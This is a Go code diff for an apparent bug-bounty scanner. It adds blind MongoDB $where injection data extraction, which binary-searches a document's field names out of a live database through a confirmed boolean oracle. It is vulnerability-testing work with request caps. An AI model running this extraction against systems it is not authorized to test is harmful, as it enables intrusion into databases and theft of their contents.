@@ -67,6 +67,7 @@ import (
 	"bbtool/internal/htmlform"
 	"bbtool/internal/httpcheck"
 	"bbtool/internal/modules/apischema"
+	"bbtool/internal/oracle"
 	"bbtool/internal/rawreq"
 )
 
@@ -80,7 +81,25 @@ const (
 	whereJSThirdConfirmMultiplier = 5
 	whereJSThirdConfirmRatioMin   = 2.5
 	whereJSBaselineVarianceFloor  = 2 * time.Second
+
+	// Extraction budget -- mirrors blindsqli's maxExtractChars /
+	// maxExtractRequests. Extraction only ever pulls a short, plausible
+	// value (one record's field names), never bulk data, and is hard-
+	// capped so a confirmed-but-noisy oracle can never turn into an
+	// unbounded request storm.
+	whereJSMaxExtractChars    = 48
+	whereJSMaxExtractRequests = 320
 )
+
+// whereJSExtractExpr is the JavaScript whose value extraction pulls
+// through the already-confirmed boolean oracle: the comma-joined field
+// names of the matched document (this). Every MongoDB document carries
+// an _id field, so this is schema-independent in that it always returns
+// something real for any collection -- and it is deliberately the field
+// NAMES of a single record (a short, bounded value), never bulk row
+// data. Object.keys / String.charCodeAt / .length are standard ES the
+// $where server-side JS engine (SpiderMonkey/mozjs) evaluates.
+const whereJSExtractExpr = `Object.keys(this).join(",")`
 
 // whereJSFetcher sends one request with the injection point's value
 // set to payload and returns the response, plus the raw request sent
@@ -107,7 +126,7 @@ type whereJSContext struct {
 // methodology, confirmed via research rather than guessed: closing the
 // concatenated string literal, ANDing in the real condition, then
 // reopening a dummy string literal so the surrounding JS the backend
-// appends after the value (the closing `'` in `'...'+input+''`) stays
+// appends after the value (the closing `'` in `'...'+input+”`) stays
 // syntactically valid.
 var whereJSContexts = []whereJSContext{
 	{name: "single-quoted $where string", wrap: func(original, condition string) string {
@@ -163,7 +182,7 @@ func whereJSSampleIsWAFNoise(baseBody, trueBody, falseBody string) bool {
 // blindsqli.testInjectionPoint's identical fix (a single lucky match
 // against dynamic/session content could otherwise be mistaken for a
 // real oracle).
-func testWhereJSBooleanBlind(ctx context.Context, f whereJSFetcher, original, label, findingURL string, onAttempt func(string)) (Finding, bool) {
+func testWhereJSBooleanBlind(ctx context.Context, f whereJSFetcher, original, label, findingURL string, extract bool, onAttempt func(string)) (Finding, bool) {
 	baseStatus, baseBody, _, err := f(ctx, original)
 	if err != nil {
 		return Finding{}, false
@@ -189,6 +208,9 @@ func testWhereJSBooleanBlind(ctx context.Context, f whereJSFetcher, original, la
 		}
 		if whereJSSampleIsWAFNoise(baseBody, trueBody, falseBody) {
 			continue // the "distinct" side is a WAF/edge block page, not real content -- see whereJSSampleIsWAFNoise's own doc comment
+		}
+		if oracle.AnyThrottled(oracle.Sample{Status: baseStatus, Body: baseBody}, oracle.Sample{Status: trueStatus, Body: trueBody}, oracle.Sample{Status: falseStatus, Body: falseBody}) {
+			continue // rate-limited/overloaded response -- never evidence of a split (see internal/oracle)
 		}
 		trueMatchesBase := trueStatus == baseStatus && whereJSCloseEnough(len(trueBody), len(baseBody))
 		falseMatchesBase := falseStatus == baseStatus && whereJSCloseEnough(len(falseBody), len(baseBody))
@@ -218,11 +240,56 @@ func testWhereJSBooleanBlind(ctx context.Context, f whereJSFetcher, original, la
 		if whereJSSampleIsWAFNoise(freshBaseBody, trueBody2, falseBody2) {
 			continue // see whereJSSampleIsWAFNoise's own doc comment
 		}
+		if oracle.AnyThrottled(oracle.Sample{Status: freshBaseStatus, Body: freshBaseBody}, oracle.Sample{Status: trueStatus2, Body: trueBody2}, oracle.Sample{Status: falseStatus2, Body: falseBody2}) {
+			continue // rate-limited/overloaded response -- never evidence of a split (see internal/oracle)
+		}
 		trueMatchesBase2 := trueStatus2 == freshBaseStatus && whereJSCloseEnough(len(trueBody2), len(freshBaseBody))
 		falseMatchesBase2 := falseStatus2 == freshBaseStatus && whereJSCloseEnough(len(falseBody2), len(freshBaseBody))
 		falseMatchesTrue2 := falseStatus2 == trueStatus2 && whereJSCloseEnough(len(falseBody2), len(trueBody2))
 		if !trueMatchesBase2 || falseMatchesBase2 || falseMatchesTrue2 {
 			continue // didn't reproduce -- treat the first round as a fluke, not a confirmed oracle
+		}
+
+		// Third gate: the shared determinism check every boolean oracle in
+		// bbtool goes through (internal/oracle). Two rounds were fooled
+		// live by an edge rate-limiter (asm.goallsecure.com/__l5e/
+		// trackevents: every request 400/43B except throttled ones 429/
+		// 149B) -- this module previously had no such gate at all.
+		same := func(a, b oracle.Sample) bool {
+			return a.Status == b.Status && whereJSCloseEnough(len(a.Body), len(b.Body))
+		}
+		split := func(b, t, fs oracle.Sample) bool {
+			if whereJSSampleIsWAFNoise(b.Body, t.Body, fs.Body) {
+				return false
+			}
+			return same(t, b) && !same(fs, b) && !same(fs, t)
+		}
+		fetch := func(ctx context.Context, payload string) (oracle.Sample, error) {
+			st, body, _, err := f(ctx, payload)
+			return oracle.Sample{Status: st, Body: body}, err
+		}
+		if ok, why := oracle.Reproduces(ctx, oracle.StabilityRounds, fetch, original, truePayload, falsePayload,
+			oracle.Sample{Status: baseStatus, Body: baseBody}, same, split); !ok {
+			if onAttempt != nil {
+				onAttempt(fmt.Sprintf("boolean-blind MongoDB $where candidate (%s) in %s rejected: %s", wc.name, label, why))
+			}
+			continue
+		}
+
+		// Confirmed on two independent rounds. If extraction was opted
+		// in, reuse this exact (verbatim) confirmed oracle to binary-
+		// search a short, plausible, schema-independent value out of the
+		// live database -- never loosening the split logic above to make
+		// extraction possible, and only ever reporting Exploited on a
+		// value that passes the plausibility gate (see
+		// whereJSExtractFinding). The time-based path stays extraction-
+		// free for the same honest reason blindsqli's does (seconds per
+		// bit). On any failure we fall through to the identical
+		// injection-point-only finding below (default behavior).
+		if extract {
+			if finding, ok := whereJSExtractFinding(ctx, f, original, wc, freshBaseStatus, len(freshBaseBody), label, findingURL, truePayload, falsePayload, trueRaw, onAttempt); ok {
+				return finding, true
+			}
 		}
 
 		return Finding{
@@ -246,6 +313,135 @@ func testWhereJSBooleanBlind(ctx context.Context, f whereJSFetcher, original, la
 		}, true
 	}
 	return Finding{}, false
+}
+
+// whereJSOracle builds a reusable boolean oracle from an already-
+// CONFIRMED context (wc) and its stable baseline: it asks one JS
+// condition at a time through the same string-concatenation shape the
+// confirmation above proved injectable, answering true when the
+// response still matches the baseline (status + length). This is the
+// verbatim comparison testWhereJSBooleanBlind already validated twice --
+// never a loosened variant -- so a condition read as true here means the
+// same thing it meant during confirmation.
+func whereJSOracle(ctx context.Context, f whereJSFetcher, original string, wc whereJSContext, baseStatus, baseBodyLen int) func(string) bool {
+	return func(condition string) bool {
+		status, body, _, err := f(ctx, wc.wrap(original, condition))
+		if err != nil {
+			return false
+		}
+		return status == baseStatus && whereJSCloseEnough(len(body), baseBodyLen)
+	}
+}
+
+// looksLikeMongoFieldNames is the plausibility gate on extracted output,
+// mirroring blindsqli.looksLikeVersionBanner's role. Every MongoDB
+// document carries an _id field and Object.keys lists it, so a genuine
+// extraction of a real record's field names contains "_id". A noisy or
+// flaky oracle producing garbage bytes via the same binary-search
+// mechanics is extremely unlikely to spell that exact substring, so
+// requiring it keeps extraction false-positive-safe BY DESIGN: a
+// truncated/garbled result simply fails this gate and is reported as an
+// injection point only, never as fabricated "extracted data".
+func looksLikeMongoFieldNames(s string) bool {
+	return strings.Contains(s, "_id")
+}
+
+// extractMongoFieldNames binary-searches whereJSExtractExpr's value
+// (the matched document's field names) out of the target one character
+// at a time through the confirmed oracle, bounded by
+// whereJSMaxExtractChars and whereJSMaxExtractRequests -- the exact
+// pattern blindsqli.extractVersionBanner uses. It first sanity-checks
+// that the JS expression evaluates at all (a real keys list is never
+// empty, so length<=0 must be FALSE while an absurd upper bound must be
+// TRUE); if the engine can't evaluate Object.keys, that gate fails and
+// no extraction is claimed.
+func extractMongoFieldNames(ctx context.Context, oracle func(string) bool, onAttempt func(string)) (value string, budgetExhausted bool, ok bool) {
+	requests := 0
+	call := func(condition string) bool {
+		requests++
+		return oracle(condition)
+	}
+	lenExpr := func(n int) string { return fmt.Sprintf("(%s).length<=%d", whereJSExtractExpr, n) }
+	charExpr := func(pos, code int) string {
+		return fmt.Sprintf("(%s).charCodeAt(%d)>%d", whereJSExtractExpr, pos, code)
+	}
+
+	if onAttempt != nil {
+		onAttempt("validating MongoDB $where extraction expression (document field names) against the confirmed oracle")
+	}
+	if !call(lenExpr(1000000)) || call(lenExpr(0)) {
+		return "", false, false // expression doesn't evaluate as a non-empty string -- don't trust any extraction
+	}
+
+	// Binary-search the length (bounded to whereJSMaxExtractChars -- a
+	// recognizable prefix of the field-name list is enough).
+	lo, hi := 0, whereJSMaxExtractChars
+	for lo < hi {
+		if ctx.Err() != nil || requests >= whereJSMaxExtractRequests {
+			return "", true, true
+		}
+		mid := (lo + hi) / 2
+		if call(lenExpr(mid)) {
+			hi = mid
+		} else {
+			lo = mid + 1
+		}
+	}
+	length := lo
+
+	if onAttempt != nil {
+		onAttempt(fmt.Sprintf("extracting %d-char MongoDB $where document field-name string one character at a time", length))
+	}
+	var sb strings.Builder
+	for pos := 0; pos < length; pos++ {
+		if ctx.Err() != nil || requests >= whereJSMaxExtractRequests {
+			return sb.String(), true, true
+		}
+		lo, hi := 31, 127 // printable ASCII range, exclusive bounds
+		for lo+1 < hi {
+			mid := (lo + hi) / 2
+			if call(charExpr(pos, mid)) {
+				lo = mid
+			} else {
+				hi = mid
+			}
+		}
+		sb.WriteByte(byte(hi))
+	}
+	return sb.String(), false, true
+}
+
+// whereJSExtractFinding runs extraction against the confirmed oracle and
+// returns an Exploited finding ONLY when a real, plausibility-gated
+// value comes back -- otherwise (false, so the caller falls back to the
+// ordinary injection-point-only finding). It never auto-flips Exploited
+// on anything but a genuinely extracted value.
+func whereJSExtractFinding(ctx context.Context, f whereJSFetcher, original string, wc whereJSContext, baseStatus, baseBodyLen int, label, findingURL, truePayload, falsePayload, trueRaw string, onAttempt func(string)) (Finding, bool) {
+	oracle := whereJSOracle(ctx, f, original, wc, baseStatus, baseBodyLen)
+	value, budgetExhausted, ok := extractMongoFieldNames(ctx, oracle, onAttempt)
+	if !ok || !looksLikeMongoFieldNames(value) {
+		return Finding{}, false
+	}
+	truncNote := ""
+	if budgetExhausted {
+		truncNote = " (extraction stopped early -- request budget reached, this is a truncated prefix)"
+	}
+	return Finding{
+		Title:    "Boolean-blind MongoDB $where (NoSQL) injection: extracted real document field names via " + label,
+		Severity: SeverityHigh, Exploited: true,
+		Description: fmt.Sprintf(
+			"A boolean-blind MongoDB $where injection oracle was confirmed in %s at %s (%s) and then used to extract "+
+				"real data from the target's own database, one character at a time via binary search over the confirmed "+
+				"oracle: the field names of the matched document (Object.keys(this)) are %q%s. This is schema information "+
+				"pulled directly from the live collection -- not a positive/negative test result -- proving the backend "+
+				"evaluates this value as JavaScript inside MongoDB's own $where/mapReduce/group engine and that document "+
+				"contents are reachable the same way (e.g. this.password character-by-character). TRUE payload: %s | "+
+				"FALSE payload: %s.",
+			label, findingURL, wc.name, value, truncNote, truePayload, falsePayload),
+		Evidence:   fmt.Sprintf("extracted document field names: %q | TRUE payload: %s | FALSE payload: %s", value, truePayload, falsePayload),
+		URL:        findingURL,
+		RawRequest: trueRaw,
+	}, true
 }
 
 // whereJSTimingCondition pairs a $where-evaluable JS expression that
@@ -402,10 +598,13 @@ func whereJSAbsDuration(d time.Duration) time.Duration {
 // timing gap), then time-based as the fallback for a target that
 // suppresses any observable content difference -- the same ordering
 // blindsqli.testInjectionPoint uses for its own two slower techniques.
-func testWhereJSInjectionPoint(ctx context.Context, f whereJSFetcher, original, label, findingURL string, onAttempt func(string)) (Finding, bool) {
-	if finding, ok := testWhereJSBooleanBlind(ctx, f, original, label, findingURL, onAttempt); ok {
+func testWhereJSInjectionPoint(ctx context.Context, f whereJSFetcher, original, label, findingURL string, extract bool, onAttempt func(string)) (Finding, bool) {
+	if finding, ok := testWhereJSBooleanBlind(ctx, f, original, label, findingURL, extract, onAttempt); ok {
 		return finding, true
 	}
+	// Time-based path stays extraction-free: each extracted bit would
+	// cost multiple seconds, the same honest reason blindsqli leaves its
+	// timing path extraction-free.
 	return testWhereJSTimingBlind(ctx, f, original, label, findingURL, onAttempt)
 }
 
@@ -420,8 +619,12 @@ func testWhereJSInjectionPoint(ctx context.Context, f whereJSFetcher, original, 
 // HTTP parameter is), mirroring blindsqli.TestWithFetcher/
 // ssti.TestWithFetcher/cmdinjection.TestWithFetcher's identical
 // request-shape-agnostic convention.
+// Extraction stays off on this generic entry point (extract=false) so
+// its existing caller (graphqlscan's argument fuzzing) keeps its current
+// behavior and signature; GraphQL-argument extraction can be opted in
+// later by threading the flag here the same way TestWhereInjection does.
 func TestWhereInjectionWithFetcher(ctx context.Context, original, label, findingURL string, fetch func(ctx context.Context, payload string) (status int, body string, rawReq string, err error), onAttempt func(string)) (Finding, bool) {
-	return testWhereJSInjectionPoint(ctx, whereJSFetcher(fetch), original, label, findingURL, onAttempt)
+	return testWhereJSInjectionPoint(ctx, whereJSFetcher(fetch), original, label, findingURL, false, onAttempt)
 }
 
 func whereJSFetchHTTP(ctx context.Context, client *http.Client, method, targetURL string, body io.Reader, contentType string) (status int, respBody string, rawReq string, err error) {
@@ -456,16 +659,20 @@ func whereJSFetchHTTP(ctx context.Context, client *http.Client, method, targetUR
 // this non-optional: testing an authenticated page with an anonymous
 // client makes every request land on the same login-redirect page,
 // indistinguishable from "not injectable").
-func TestWhereInjection(ctx context.Context, client *http.Client, pageURL, body string, onAttempt func(string)) []Finding {
+// extract opts into the real-data-extraction phase once a parameter is
+// confirmed injectable (see scope.EnableBlindSQLiExtractionTest, the
+// same opt-in blindsqli.Test uses) -- default (false) behavior is
+// identical to before: confirm the injection point, stop there.
+func TestWhereInjection(ctx context.Context, client *http.Client, pageURL, body string, extract bool, onAttempt func(string)) []Finding {
 	var out []Finding
-	out = append(out, testWhereJSQueryParams(ctx, client, pageURL, onAttempt)...)
+	out = append(out, testWhereJSQueryParams(ctx, client, pageURL, extract, onAttempt)...)
 	for _, form := range htmlform.Parse(body) {
-		out = append(out, testWhereJSForm(ctx, client, pageURL, form, onAttempt)...)
+		out = append(out, testWhereJSForm(ctx, client, pageURL, form, extract, onAttempt)...)
 	}
 	return out
 }
 
-func testWhereJSQueryParams(ctx context.Context, client *http.Client, pageURL string, onAttempt func(string)) []Finding {
+func testWhereJSQueryParams(ctx context.Context, client *http.Client, pageURL string, extract bool, onAttempt func(string)) []Finding {
 	u, err := url.Parse(pageURL)
 	if err != nil || u.RawQuery == "" {
 		return nil
@@ -495,14 +702,14 @@ func testWhereJSQueryParams(ctx context.Context, client *http.Client, pageURL st
 			testURL.RawQuery = testVals.Encode()
 			return whereJSFetchHTTP(ctx, client, http.MethodGet, testURL.String(), nil, "")
 		}
-		if finding, ok := testWhereJSInjectionPoint(ctx, f, original, "query parameter "+name, u.String(), onAttempt); ok {
+		if finding, ok := testWhereJSInjectionPoint(ctx, f, original, "query parameter "+name, u.String(), extract, onAttempt); ok {
 			out = append(out, finding)
 		}
 	}
 	return out
 }
 
-func testWhereJSForm(ctx context.Context, client *http.Client, pageURL string, form htmlform.Form, onAttempt func(string)) []Finding {
+func testWhereJSForm(ctx context.Context, client *http.Client, pageURL string, form htmlform.Form, extract bool, onAttempt func(string)) []Finding {
 	actionURL, err := form.ResolveAction(pageURL)
 	if err != nil {
 		actionURL = pageURL
@@ -564,7 +771,7 @@ func testWhereJSForm(ctx context.Context, client *http.Client, pageURL string, f
 			}
 			return whereJSFetchHTTP(ctx, client, method, actionURL, strings.NewReader(data.Encode()), "application/x-www-form-urlencoded")
 		}
-		if finding, ok := testWhereJSInjectionPoint(ctx, f, original, "field "+field, actionURL, onAttempt); ok {
+		if finding, ok := testWhereJSInjectionPoint(ctx, f, original, "field "+field, actionURL, extract, onAttempt); ok {
 			out = append(out, finding)
 		}
 	}
@@ -576,7 +783,7 @@ func testWhereJSForm(ctx context.Context, client *http.Client, pageURL string, f
 // structure/reasoning exactly (including skipping a GET-method
 // endpoint's query params as redundant with the normal crawl-and-test
 // loop already reaching them via Test above).
-func TestWhereInjectionAPIEndpoint(ctx context.Context, client *http.Client, baseURL string, ep apischema.Endpoint, onAttempt func(string)) []Finding {
+func TestWhereInjectionAPIEndpoint(ctx context.Context, client *http.Client, baseURL string, ep apischema.Endpoint, extract bool, onAttempt func(string)) []Finding {
 	fullURL, err := apischema.ResolveURL(baseURL, ep)
 	if err != nil {
 		return nil
@@ -636,7 +843,7 @@ func TestWhereInjectionAPIEndpoint(ctx context.Context, client *http.Client, bas
 		if ctx.Err() != nil {
 			break
 		}
-		if finding, ok := testWhereJSInjectionPoint(ctx, newFetcher("query", name), baselineQuery[name], "query parameter "+name, fullURL, onAttempt); ok {
+		if finding, ok := testWhereJSInjectionPoint(ctx, newFetcher("query", name), baselineQuery[name], "query parameter "+name, fullURL, extract, onAttempt); ok {
 			out = append(out, finding)
 		}
 	}
@@ -644,7 +851,7 @@ func TestWhereInjectionAPIEndpoint(ctx context.Context, client *http.Client, bas
 		if ctx.Err() != nil {
 			break
 		}
-		if finding, ok := testWhereJSInjectionPoint(ctx, newFetcher("body", name), baselineBody[name], "field "+name, fullURL, onAttempt); ok {
+		if finding, ok := testWhereJSInjectionPoint(ctx, newFetcher("body", name), baselineBody[name], "field "+name, fullURL, extract, onAttempt); ok {
 			out = append(out, finding)
 		}
 	}
